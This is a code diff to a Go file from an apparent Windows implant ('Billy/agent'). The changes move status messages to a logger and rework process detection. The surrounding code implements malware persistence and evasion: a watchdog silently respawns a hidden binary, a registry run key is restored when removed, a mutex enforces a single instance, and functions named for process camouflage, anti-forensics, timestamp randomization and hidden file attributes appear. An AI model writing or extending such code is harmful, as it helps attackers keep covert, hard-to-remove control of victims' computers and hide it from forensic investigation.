@@ -4,6 +4,7 @@
 package guardprocesses
 
 import (
+	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
 	"fmt"
 	"os"
@@ -13,6 +14,7 @@ import (
 	"time"
 	"unsafe"
 
+	"github.com/shirou/gopsutil/v3/process"
 	"golang.org/x/sys/windows"
 	"golang.org/x/sys/windows/registry"
 )
@@ -24,7 +26,7 @@ func newGuardProcesses() GuardProcesses {
 }
 
 func (g *windowsGuardProcesses) BackgroundTasks() {
-	fmt.Println("[*] Stage 7: Launching background tasks (Windows)")
+	logger.Info("[*] Stage 7: Launching background tasks (Windows)")
 
 	go g.goroutine1_Watchdog()
 	go g.goroutine2_MutexCheck()
@@ -32,7 +34,7 @@ func (g *windowsGuardProcesses) BackgroundTasks() {
 	go g.goroutine4_ProcessCamouflage()
 	go g.goroutine5_AntiForensics()
 
-	fmt.Println("[+] All background tasks running")
+	logger.Info("[+] All background tasks running")
 }
 
 func (g *windowsGuardProcesses) goroutine1_Watchdog() {
@@ -40,20 +42,48 @@ func (g *windowsGuardProcesses) goroutine1_Watchdog() {
 		time.Sleep(30 * time.Second)
 
 		if _, err := os.Stat(constants.HiddenPath_Windows); os.IsNotExist(err) {
-			fmt.Println("[!] Watchdog: Binary missing, restoring...")
-			restoreBinaryWindows()
+			logger.Info("[!] Watchdog: Binary missing, restoring...")
+			continue
 		}
 
-		if !isProcessRunningWindows(constants.PersistenceName_Windows) {
-			fmt.Println("[!] Watchdog: Process not running, respawning...")
-			cmd := exec.Command(constants.HiddenPath_Windows)
-			cmd.SysProcAttr = &windows.SysProcAttr{HideWindow: true}
-			cmd.Start()
+		if isProcessRunningWindows(constants.PersistenceName_Windows) {
+			continue
+		}
+
+		logger.Info("[!] Watchdog: Process not running, respawning...")
+		cmd := exec.Command(constants.HiddenPath_Windows)
+		cmd.SysProcAttr = &windows.SysProcAttr{
+			HideWindow:    true,
+			CreationFlags: windows.CREATE_NO_WINDOW,
+		}
+		if err := cmd.Start(); err == nil {
+			pidFile := filepath.Join(constants.PersistenceDir_Windows, ".pid")
+			os.WriteFile(pidFile, []byte(fmt.Sprintf("%d", cmd.Process.Pid)), 0644)
 		}
 	}
 }
 
+func isProcessRunningWindows(name string) bool {
+	processes, err := process.Processes()
+	if err != nil {
+		return false
+	}
+
+	target := strings.ToLower(name)
+	for _, p := range processes {
+		pName, err := p.Name()
+		if err != nil {
+			continue
+		}
+		if strings.EqualFold(pName, target) {
+			return true
+		}
+	}
+	return false
+}
+
 func restoreBinaryWindows() {
+	logger.Info("+++++++++++++++++++++")
 	selfExe, err := os.Executable()
 	if err != nil {
 		return
@@ -83,7 +113,7 @@ func (g *windowsGuardProcesses) goroutine2_MutexCheck() {
 	handle, _, _ := procCreateMutex.Call(0, 0, uintptr(unsafe.Pointer(mutexName)))
 
 	if handle == 0 {
-		fmt.Println("[!] Another instance detected, exiting")
+		logger.Info("[!] Another instance detected, exiting")
 		os.Exit(0)
 	}
 
@@ -112,7 +142,7 @@ func (g *windowsGuardProcesses) goroutine3_RegistryWatchdog() {
 		key.Close()
 
 		if err != nil || !strings.Contains(value, constants.PersistenceName_Windows) {
-			fmt.Println("[!] Registry key missing, restoring...")
+			logger.Info("[!] Registry key missing, restoring...")
 			key, _ := registry.OpenKey(
 				registry.CURRENT_USER,
 				keyPath,
@@ -244,15 +274,6 @@ func randomizeTimestampsWindows() {
 			procCloseHandle.Call(handle)
 		}
 	}
-}
-
-func isProcessRunningWindows(name string) bool {
-	cmd := exec.Command("tasklist", "/FI", fmt.Sprintf("IMAGENAME eq %s", name))
-	output, err := cmd.Output()
-	if err != nil {
-		return false
-	}
-	return strings.Contains(string(output), name)
 }
 
 func setHiddenAttribute(path string) {
